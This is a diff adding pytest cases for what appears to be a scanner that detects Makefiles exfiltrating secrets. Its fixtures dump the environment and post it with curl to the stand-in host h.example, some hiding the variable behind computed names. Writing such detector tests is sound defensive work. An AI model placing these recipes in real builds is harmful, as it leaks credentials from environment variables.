@@ -591,3 +591,36 @@ def test_a_line_with_no_computed_name_is_not_floored_for_one():
 
 def test_a_reference_name_longer_than_the_scan_is_computed():
     assert textmap._computed("$(" + "a" * 300 + ")")
+
+
+# --- follow-up round 4: a computed name in a send, in a file that binds the environment ----------------------------------------------
+
+def _reasons_on(text: str, line: int) -> set[str]:
+    return {reason for number, reason in _lines(text) if number == line}
+
+
+_COMPUTED_SENDS = {
+    "computed": "N := X\nX := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n",
+    "computed_name": "N := X\n$(N) := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "decoys": "".join(f"A{n:02d} := {n}\n" for n in range(40)) + "N := Z\nZ := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n",
+    "bang": "N := X\nX != printenv\nall:\n\tcurl -d \"$($(N)_V)\" https://h.example\n",
+    "continued": "N := X\nX := $(shell env)\nall:\n\tcurl \\\n\t  -d \"$($(N))\" https://h.example\n",
+}
+
+
+@pytest.mark.parametrize("name", sorted(_COMPUTED_SENDS))
+def test_a_computed_name_in_a_send_is_reported_when_the_file_binds_the_environment(name):
+    text = _COMPUTED_SENDS[name]
+    line = next(number for number, row in enumerate(text.split("\n"), 1) if row.startswith("\tcurl"))
+    assert _reasons_on(text, line) & {"U", "Us", "E1"}, name
+
+
+def test_a_computed_name_in_a_send_adds_nothing_when_the_file_binds_no_environment():
+    text = "N := X\nX := $(shell git rev-parse HEAD)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n"
+    assert _lines(text) == []
+    assert _lines("PKG_V := 1\nall:\n\tcurl -d \"$($(PKG)_V)\" https://h.example\n") == []
+
+
+def test_a_computed_name_with_no_send_adds_nothing_when_the_file_binds_the_environment():
+    text = "N := X\nX := $(shell env)\nall:\n\tcc -o out $($(N)) main.c\n"
+    assert _lines(text) == []
